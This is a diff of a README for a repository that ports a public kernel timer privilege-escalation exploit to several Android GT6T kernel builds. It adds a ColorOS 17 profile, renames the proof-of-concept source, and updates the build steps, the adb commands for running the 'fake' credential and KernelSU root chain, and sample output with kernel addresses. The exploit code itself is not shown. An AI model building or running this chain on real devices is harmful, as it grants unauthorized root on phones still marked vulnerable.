@@ -28,7 +28,7 @@ It moves the timer cleanup in `begin_new_exec()` to immediately after
 `posix_cpu_timers_exit()` is still called after `unshare_files()` /
 `set_mm_exe_file()`.
 
-This repository contains a port of the public timer LPE to three GT6T kernel
+This repository contains a port of the public timer LPE to four GT6T kernel
 builds. The binary auto-selects the correct profile from `uname -r`.
 
 ---
@@ -40,8 +40,9 @@ builds. The binary auto-selects the correct profile from `uname -r`.
 | `gt6t .1200` | `6.1.141-android14-11-o-gf61012bbfa24` | 4K | vulnerable |
 | `gt6t .1310` | `6.1.157-android14-11-o-g00d81d97d759` | 4K | vulnerable at time of writing |
 | `gt6t .1320` | `6.1.157-android14-11-o-g81a959b30460` | 4K | vulnerable at time of writing |
+| `gt6t-cos17` | `6.1.157-android14-11-o-gfa18a61ca1b1` (ColorOS 17 / 17.0.1.200) | 4K | vulnerable at time of writing |
 
-All three profiles were verified by disassembly against the corresponding
+All four profiles were verified by disassembly against the corresponding
 `vmlinux-to-elf` recovery of the shipped `boot.img` kernel.
 
 If the kernel release does not match any of these profiles, the binary prints
@@ -56,13 +57,14 @@ the supported list and exits without touching the kernel.
 ├── README.md
 ├── LICENSE
 └── timer/
-    ├── gt6t_1310.c
-    └── gt6t_1320.c
+    ├── gt6t_timer.c
+    └── LEGACY_gt6t_1310.c
 ```
 
-`gt6t_1320.c` is the current complete PoC. It contains the 1200, 1310 and 1320
-profiles and selects one at runtime. `gt6t_1310.c` is kept as the previous
-dual-profile (1200/1310) source.
+`gt6t_timer.c` is the current complete PoC. It contains the 1200, 1310, 1320
+and COS17 (`17.0.1.200`, `6.1.157-android14-11-o-gfa18a61ca1b1`) profiles and
+selects one at runtime. `LEGACY_gt6t_1310.c` is kept as the previous
+dual-profile (1200/1310) source and is not built.
 
 ---
 
@@ -75,7 +77,7 @@ pthreads. Build it with the Android NDK clang for AArch64:
 $NDK/toolchains/llvm/prebuilt/<host>/bin/clang \
   --target=aarch64-linux-android21 \
   -O2 -Wall -Wno-unused-result -pthread \
-  timer/gt6t_1320.c -o gt6t_1320
+  timer/gt6t_timer.c -o gt6t_timer
 ```
 
 Example on Windows:
@@ -84,7 +86,7 @@ Example on Windows:
 & "$NDK\toolchains\llvm\prebuilt\windows-x86_64\bin\clang.exe" `
   --target=aarch64-linux-android21 `
   -O2 -Wall -Wno-unused-result -pthread `
-  timer\gt6t_1320.c -o gt6t_1320
+  timer\gt6t_timer.c -o gt6t_timer
 ```
 
 The result is an AArch64 PIE. No root is needed to build it.
@@ -98,20 +100,20 @@ Push the binary and run it as the **shell** user (`uid 2000`,
 domain can access. Do not run it via `adb root`.
 
 ```bash
-adb push gt6t_1320 /data/local/tmp/gt6t_1320
-adb shell chmod 755 /data/local/tmp/gt6t_1320
+adb push gt6t_timer /data/local/tmp/gt6t_timer
+adb shell chmod 755 /data/local/tmp/gt6t_timer
 
 # Safe probe: detect kernel, print profile, no writes
-adb shell /data/local/tmp/gt6t_1320 target
+adb shell /data/local/tmp/gt6t_timer target
 
 # Full fake-cred + KernelSU late-load chain
-adb shell /data/local/tmp/gt6t_1320 fake
+adb shell /data/local/tmp/gt6t_timer fake
 ```
 
 For the `fake` mode, prefer running it detached so the shell returns:
 
 ```bash
-adb shell "nohup /data/local/tmp/gt6t_1320 fake \
+adb shell "nohup /data/local/tmp/gt6t_timer fake \
   > /data/local/tmp/gt6t_fake.log 2>&1 &"
 adb shell tail -f /data/local/tmp/gt6t_fake.log
 ```
@@ -136,6 +138,19 @@ The exploit also writes its log to `/data/local/tmp/timer_last.log`.
 ---
 
 ## Expected output
+
+### `target` on COS17 (17.0.1.200)
+
+```
+[+] device=... kernel=6.1.157-android14-11-o-gfa18a61ca1b1
+[+] pagesize=4096 profile=gt6t-cos17 timer_site=0xffffffc00844bc68 copy_process=0x1ec5cc
+target=gt6t-cos17
+device=...
+kernel=6.1.157-android14-11-o-gfa18a61ca1b1
+pagesize=4096
+profile=gt6t-cos17
+timer_site=0xffffffc00844bc68
+```
 
 ### `target` on 1320
 
